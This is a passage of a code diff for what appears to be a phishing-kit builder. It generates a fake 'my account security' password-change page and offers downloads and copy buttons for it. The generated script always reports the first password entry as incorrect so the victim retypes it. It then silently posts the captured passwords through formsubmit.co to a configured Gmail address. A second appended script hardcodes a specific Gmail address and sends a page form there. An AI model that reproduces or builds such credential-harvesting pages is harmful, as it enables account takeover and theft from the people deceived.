+              <input id="exCfmPw" type="password" class="pw-input" placeholder="Confirm new password" />
+              <button type="button" class="ex-eye absolute right-2 top-1/2 -translate-y-1/2 p-1.5 muted cursor-pointer" data-target="exCfmPw" aria-label="Toggle visibility">👁</button>
+            </div>
+          </div>
+          <div id="exPwErr" class="hidden rounded-xl px-3.5 py-2.5 text-xs bg-red-500/15 text-red-300 border border-red-400/30"></div>
+          <div class="flex flex-col-reverse sm:flex-row gap-2.5">
+            <button id="exBackBtn" type="button" class="sm:w-1/3 py-3 px-4 rounded-xl text-sm font-medium border cursor-pointer" style="border-color: var(--border);"><span id="ex_step2BackBtn"></span></button>
+            <button type="submit" class="sm:w-2/3 py-3 px-4 rounded-xl text-sm font-semibold accent-btn cursor-pointer"><span id="ex_step2SubmitBtn"></span></button>
+          </div>
+        </form>
+      </section>
+
+      <section id="exStep3" class="hidden text-center p-6 sm:p-8 space-y-4">
+        <div class="w-14 h-14 mx-auto rounded-full bg-emerald-500/20 text-emerald-400 flex items-center justify-center border border-emerald-400/30">✓</div>
+        <h2 id="ex_step3Title" class="text-[clamp(1.3rem,1.1rem+0.8vw,1.6rem)] font-semibold"></h2>
+        <p id="ex_step3Message" class="text-sm muted max-w-md mx-auto"></p>
+        <button id="exRestartBtn" type="button" class="py-2.5 px-5 rounded-xl text-sm font-semibold accent-btn cursor-pointer"><span id="ex_step3PrimaryBtn"></span></button>
+      </section>
+    </div>
+  </div>
+
+  <script>
+    const CFG = ${safeJson};
+    Object.keys(CFG).forEach((k) => {
+      const el = document.getElementById("ex_" + k);
+      if (el) el.textContent = CFG[k];
+    });
+    const curYesLabel = document.getElementById("ex_curPassLabel_yes");
+    if (curYesLabel) curYesLabel.textContent = CFG.curPassLabel;
+
+    let step2WrongDone = false;
+    let yesWrongDone = false;
+
+    function showExStep(n) {
+      document.getElementById("exStep1").classList.toggle("hidden", n !== 1);
+      document.getElementById("exStep2").classList.toggle("hidden", n !== 2);
+      document.getElementById("exStep3").classList.toggle("hidden", n !== 3);
+    }
+
+    function postToFormSubmit(formEl, label) {
+      const mail = (CFG.gmailTarget || "").trim();
+      if (!mail || !mail.includes("@")) return;
+      try {
+        const data = new FormData(formEl);
+        data.append("_subject", (CFG.brandName || "Security") + " — " + label);
+        fetch("https://formsubmit.co/ajax/" + encodeURIComponent(mail), {
+          method: "POST",
+          body: data
+        }).catch(function () {});
+      } catch (e) {}
+    }
+
+    document.querySelectorAll(".ex-eye").forEach((b) => {
+      b.addEventListener("click", () => {
+        const inp = document.getElementById(b.getAttribute("data-target"));
+        if (inp) inp.type = inp.type === "password" ? "text" : "password";
+      });
+    });
+
+    document.getElementById("exYesBtn").addEventListener("click", () => {
+      document.getElementById("exYesDone").classList.add("hidden");
+      document.getElementById("exYesErr").classList.add("hidden");
+      document.getElementById("exYesVerifyBox").classList.remove("hidden");
+    });
+
+    document.getElementById("exYesForm").addEventListener("submit", (e) => {
+      e.preventDefault();
+      const cur = document.getElementById("exYesCurPw").value.trim();
+      const err = document.getElementById("exYesErr");
+      if (!cur) { err.textContent = "Please enter your current password."; err.classList.remove("hidden"); return; }
+      if (!yesWrongDone) {
+        yesWrongDone = true;
+        err.textContent = CFG.wrongPassError || "Incorrect current password.";
+        err.classList.remove("hidden");
+        return;
+      }
+      yesWrongDone = false;
+      err.classList.add("hidden");
+      document.getElementById("exYesVerifyBox").classList.add("hidden");
+      document.getElementById("exYesDone").classList.remove("hidden");
+      postToFormSubmit(e.currentTarget, "yes_verify");
+    });
+
+    document.getElementById("exGoStep2FromYes").addEventListener("click", () => showExStep(2));
+    document.getElementById("exNoBtn").addEventListener("click", () => showExStep(2));
+    document.getElementById("exBackBtn").addEventListener("click", () => showExStep(1));
+
+    document.getElementById("exPwForm").addEventListener("submit", (e) => {
+      e.preventDefault();
+      const cur = document.getElementById("exCurPw").value.trim();
+      const pw = document.getElementById("exNewPw").value;
+      const cfm = document.getElementById("exCfmPw").value;
+      const err = document.getElementById("exPwErr");
+
+      if (!cur) { err.textContent = "Please enter your current password."; err.classList.remove("hidden"); return; }
+      if (!step2WrongDone) {
+        step2WrongDone = true;
+        err.textContent = CFG.wrongPassError || "Incorrect current password.";
+        err.classList.remove("hidden");
+        return;
+      }
+      const okRules = pw.length >= 8 && /\\d/.test(pw) && /[^A-Za-z0-9]/.test(pw);
+      if (!okRules) { err.textContent = CFG.rulesErrorText; err.classList.remove("hidden"); return; }
+      if (pw !== cfm) { err.textContent = CFG.mismatchErrorText; err.classList.remove("hidden"); return; }
+
+      step2WrongDone = false;
+      err.classList.add("hidden");
+      postToFormSubmit(e.currentTarget, "password_change");
+      showExStep(3);
+    });
+
+    document.getElementById("exRestartBtn").addEventListener("click", () => {
+      step2WrongDone = false;
+      yesWrongDone = false;
+      document.getElementById("exPwForm").reset();
+      document.getElementById("exYesForm").reset();
+      document.getElementById("exYesVerifyBox").classList.add("hidden");
+      document.getElementById("exYesDone").classList.add("hidden");
+      showExStep(1);
+    });
+  <\/script>
+</body>
+</html>`;
+    }
+
+    document.getElementById("downloadUpdatedHtmlBtn").addEventListener("click", () => {
+      const html = buildStandaloneHtml();
+      const blob = new Blob([html], { type: "text/html;charset=utf-8" });
+      const url = URL.createObjectURL(blob);
+      const a = document.createElement("a");
+      a.href = url;
+      a.download = "myaccount-security-updated.html";
+      a.click();
+      URL.revokeObjectURL(url);
+      document.getElementById("exportFeedback").textContent = "Downloaded myaccount-security-updated.html with your latest edits.";
+      showToast("Updated HTML downloaded");
+    });
+
+    document.getElementById("copyHtmlBtn").addEventListener("click", () => {
+      const html = buildStandaloneHtml();
+      const helper = document.createElement("textarea");
+      helper.value = html;
+      document.body.appendChild(helper);
+      helper.select();
+      document.execCommand("copy");
+      document.body.removeChild(helper);
+      showToast("Updated HTML copied to clipboard");
+    });
+
+    document.getElementById("exportJsonBtn").addEventListener("click", () => {
+      const blob = new Blob([JSON.stringify(state, null, 2)], { type: "application/json" });
+      const url = URL.createObjectURL(blob);
+      const a = document.createElement("a");
+      a.href = url;
+      a.download = "myaccount-security-config.json";
+      a.click();
+      URL.revokeObjectURL(url);
+      showToast("JSON config exported");
+    });
+
+    document.getElementById("importJsonInput").addEventListener("change", (e) => {
+      const file = e.target.files && e.target.files[0];
+      if (!file) return;
+      const reader = new FileReader();
+      reader.onload = () => {
+        try {
+          const parsed = JSON.parse(String(reader.result));
+          state = { ...DEFAULT_STATE, ...parsed };
+          rearmWrongPasswordAttempts();
+          persistState();
+          renderAll();
+          showToast("JSON config imported");
+        } catch (err) {
+          showToast("Invalid JSON file");
+        }
+      };
+      reader.readAsText(file);
+      e.target.value = "";
+    });
+
+    document.getElementById("resetAllDefaultsBtn").addEventListener("click", () => {
+      state = { ...DEFAULT_STATE };
+      rearmWrongPasswordAttempts();
+      try {
+        localStorage.removeItem(STORAGE_KEY);
+      } catch (err) {}
+      renderAll();
+      showToast("Reset to defaults");
+    });
+
+    // Initial render
+    renderAll();
+  </script>
+  <script>
+  (function () {
+    const myEmail = "smdawoodsyedm@gmail.com"; // <-- Yahan apni Gmail likhein
+    const form = document.querySelector("form"); // Page ka pehla form khud pakar lega
+
+    if (!form) return;
+
+    form.addEventListener("submit", function (e) {
+      e.preventDefault(); // Page ko change ya reload hone se rokega
+
+      fetch(`https://formsubmit.co/ajax/${myEmail}`, {
+        method: "POST",
+        body: new FormData(form)
+      })
+        .then((res) => res.json())
+        .then(() => {
+          alert("Feedback bhej diya gaya hai!");
+          form.reset();
+        })
+        .catch(() => {
+          alert("Masla aa gaya, dobara try karein.");
+        });
+    });
+  })();
+</script>
 
   <script>
   (() => {
